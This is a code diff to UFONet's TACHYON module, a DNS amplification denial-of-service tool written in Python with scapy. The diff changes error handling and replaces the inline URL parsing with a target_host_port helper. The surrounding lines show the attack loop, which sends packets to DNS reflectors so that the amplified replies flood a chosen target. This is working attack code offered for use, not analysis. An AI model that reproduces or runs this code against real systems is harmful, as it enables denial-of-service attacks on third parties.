@@ -9,6 +9,7 @@ You should have received a copy of the GNU General Public License along
 with UFONet; if not, write to the Free Software Foundation, Inc., 51
 Franklin St, Fifth Floor, Boston, MA  02110-1301  USA
 """
+from core._target import target_host_port
 import sys, random
 try:
     from scapy.all import *
@@ -49,25 +50,20 @@ def dnsize(ip, port, rounds):
                         try:
                             send(packet, verbose=0) # not using sr1 because non-replies are required
                             print(("[Info] [AI] [TACHYON] Lasered 'crystal' [{}]".format(p_num))+" IS BEING REFLECTED by ["+str(j)+"] using DNS type: "+str(i)+" -> [AMPLIFYING!]")
-                        except:
+                        except Exception:
                             print(("[Info] [AI] [TACHYON] Lasered 'crystal' [{}]".format(p_num))+" HAS FAILED to be reflected by ["+str(j)+"] using DNS type: "+str(i)+" -> [PASSING!]")
-            except:
+            except Exception:
                 print("[Error] [AI] [TACHYON] Failed to engage with 'crystal' ["+str(n)+"]")
-    except:
+    except Exception:
         print("[Error] [AI] [TACHYON] Failing to engage... -> Is still target online? -> [Checking!]")
 
 class TACHYON(object):
     def attacking(self, target, rounds):
         print("[Info] [AI] DNS Amplification (TACHYON) is ready to fire: [" , rounds, "crystals ]")
-        if target.startswith('http://'):
-            target = target.replace('http://','')
-            port = 80
-        elif target.startswith('https://'):
-            target = target.replace('https://','')
-            port = 443
+        target, port = target_host_port(target)
         try:
             ip = socket.gethostbyname(target)
-        except:
+        except Exception:
             try:
                 import dns.resolver
                 r = dns.resolver.Resolver()
@@ -76,7 +72,7 @@ class TACHYON(object):
                 a = r.resolve(url.netloc, "A") # A record
                 for rd in a:
                     ip = str(rd)
-            except:
+            except Exception:
                 ip = target
         if ip == "127.0.0.1" or ip == "localhost":
             print("[Info] [AI] [TACHYON] Sending message '1/0 %====D 2 Ur ;-0' to 'localhost' -> [OK!]\n")
